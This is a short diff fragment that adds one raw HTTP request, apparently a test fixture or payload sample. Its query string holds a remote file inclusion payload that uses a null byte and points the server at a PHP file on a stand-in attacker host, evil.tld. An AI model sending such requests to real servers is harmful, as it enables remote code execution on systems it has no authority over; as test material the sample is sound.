@@ -1,0 +1,4 @@
+GET /a?file=/*%00*/include%3Dhttps://evil.tld/x.php HTTP/1.1
+Host: demo.example.com
+Connection: close
+
